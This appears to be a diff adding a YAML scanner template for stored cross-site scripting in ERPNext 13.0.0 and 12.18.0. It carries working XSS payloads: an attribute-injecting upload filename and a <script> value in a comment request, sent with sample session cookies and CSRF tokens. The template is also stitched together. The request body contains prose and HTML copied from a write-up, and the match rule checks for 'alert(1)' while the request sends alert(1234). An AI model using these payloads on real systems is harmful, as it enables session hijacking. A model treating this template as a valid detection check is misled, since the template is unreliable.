@@ -1,0 +1,131 @@
+Id:
+VulnIde: 'vuln-Tss-5069'
+Name: 'ERPNext-13.0.0-12.18.0-中的多个XSS漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: POST
+    Url: '/api/method/upload_file'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:78.0) Gecko/20100101 Firefox/78.0
+      Accept: application/json
+      X-Frappe-CSRF-Token: e6532d5e7bef6360c9646d58e0940e8004820db8704ab3dad1d2d875
+      Content-Type: multipart/form-data; boundary=---------------------------173872902410009950314171894076
+      Referer: http://sqlprodtest.local:1080/desk
+      Cookie: sid=0dfe3b41ff7d0a368a4f28cea4f45ce41b2eadec833c5bc42105355e; system_user=yes; full_name=Administrator; user_id=Administrator; user_image=; io=o0Bglip9YmrzxZj9AAAX
+    PostData: |-
+      -----------------------------173872902410009950314171894076
+      Content-Disposition: form-data; name="file"; filename="user-enum.png\" onmouseover=\"alert(1234)\""
+      Content-Type: image/png
+      PNG
+      (...)
+      HTML code snippet from erpnext-server.com/desk#List/File/Home.
+      The user is able to escape the context of the title attribute and add an onmouseover event which triggers the JavaScript:
+      <div class="level list-row small">
+      <div class="level-left ellipsis">
+      <div class="list-row-col ellipsis list-subject level">
+      <input class="level-item list-row-checkbox hidden-xs" type="checkbox" data-name="a5ff65f666">
+      <span class="level-item  ellipsis" title="user-enum.png" onmouseover="alert(1234)" "="">
+      <a class="ellipsis" href="#Form/File/a5ff65f666" title="user-enum.png" onmouseover="alert(1234)" "="">
+      <i class="octicon octicon-file-text text-muted" style="width: 16px;"></i>
+      <span>user-enum.png" onmouseover="alert(1234)"</span>
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: |-
+      alert(1)
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-79'
+CvssScore: '6.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】ERPNext-13.0.0-12.18.0-中的多个XSS漏洞
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EERPNext-13.0.0-12.18.0-中的多个XSS漏洞%3C/h1%3E
+  %3Cp%3ETrovent Security GmbH在当前的ERPNext软件版本（13.0.0和12.18.0）中发现了多个跨站点脚本漏洞。攻击者可能利用此攻击来窃取会话cookie，安装JavaScript键盘记录程序等。%3C/p%3E
+  %3Cp%3Epoc：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /api/method/frappe.desk.form.utils.add_comment HTTP/1.1
+  Host: sqlprodtest.local:1080
+  User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:78.0) Gecko/20100101 Firefox/78.0
+  Accept: application/json
+  Accept-Language: en-US,en;q=0.5
+  Accept-Encoding: gzip, deflate
+  Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+  X-Frappe-CSRF-Token: e6532d5e7bef6360c9646d58e0940e8004820db8704ab3dad1d2d875
+  X-Frappe-CMD:
+  X-Requested-With: XMLHttpRequest
+  Content-Length: 157
+  Origin: http://sqlprodtest.local:1080
+  Connection: close
+  Referer: http://sqlprodtest.local:1080/desk
+  Cookie: sid=0dfe3b41ff7d0a368a4f28cea4f45ce41b2eadec833c5bc42105355e; system_user=yes; full_name=Administrator; user_id=Administrator; user_image=;io=Ly9MpKRfK_nrKpurAAAN
+  reference_doctype=User&reference_name=%3cscript%3ealert(1)%3c%2fscript%3e&content=xsstest&comment_email=Administrator
+  RESPONSE (removed the Stack Trace for better readability):
+  HTTP/1.1 417 EXPECTATION FAILED
+  Server: nginx/1.1
+  
+  【判定依据】payload 原样回显于响应即判定。
+  【语料来源】xsssql（xsssql/aid-6791）
+Solution: |-
+  对所有用户可控输出按上下文转义（HTML/属性/JS 编码）；富文本走服务端白名单净化；配置 CSP。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=106791
+  https://www.yuque.com/lemonlove7/wiki/ffoggv
+  https://www.yuque.com/lemonlove7/wiki/ffoggv%3C/a%3E%3C/p%3E
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: ERPNext-13.0.0-12.18.0-中的多个XSS漏洞
+    Description: |
+      【语料描述】ERPNext-13.0.0-12.18.0-中的多个XSS漏洞
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EERPNext-13.0.0-12.18.0-中的多个XSS漏洞%3C/h1%3E
+      %3Cp%3ETrovent Security GmbH在当前的ERPNext软件版本（13.0.0和12.18.0）中发现了多个跨站点脚本漏洞。攻击者可能利用此攻击来窃取会话cookie，安装JavaScript键盘记录程序等。%3C/p%3E
+      %3Cp%3Epoc：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /api/method/frappe.desk.form.utils.add_comment HTTP/1.1
+      Host: sqlprodtest.local:1080
+      User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:78.0) Gecko/20100101 Firefox/78.0
+      Accept: application/json
+      Accept-Language: en-US,en;q=0.5
+      Accept-Encoding: gzip, deflate
+      Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+      X-Frappe-CSRF-Token: e6532d5e7bef6360c9646d58e0940e8004820db8704ab3dad1d2d875
+      X-Frappe-CMD:
+      X-Requested-With: XMLHttpRequest
+      Content-Length: 157
+      Origin: http://sqlprodtest.local:1080
+      Connection: close
+      Referer: http://sqlprodtest.local:1080/desk
+      Cookie: sid=0dfe3b41ff7d0a368a4f28cea4f45ce41b2eadec833c5bc42105355e; system_user=yes; full_name=Administrator; user_id=Administrator; user_image=;io=Ly9MpKRfK_nrKpurAAAN
+      reference_doctype=User&reference_name=%3cscript%3ealert(1)%3c%2fscript%3e&content=xsstest&comment_email=Administrator
+      RESPONSE (removed the Stack Trace for better readability):
+      HTTP/1.1 417 EXPECTATION FAILED
+      Server: nginx/1.1
+      
+      【判定依据】payload 原样回显于响应即判定。
+      【语料来源】xsssql（xsssql/aid-6791）
+    Solution: |
+      对所有用户可控输出按上下文转义（HTML/属性/JS 编码）；富文本走服务端白名单净化；配置 CSP。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Cross-Site Scripting (xsssql aid-6791)
+    Description: |
+      [Corpus] Cross-Site Scripting in the component described by the article (aid-6791). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Escape all user-controlled output by context (HTML/attribute/JS encoding); sanitize rich text with server-side allowlists; configure CSP.
+    AffectedProducts: ""
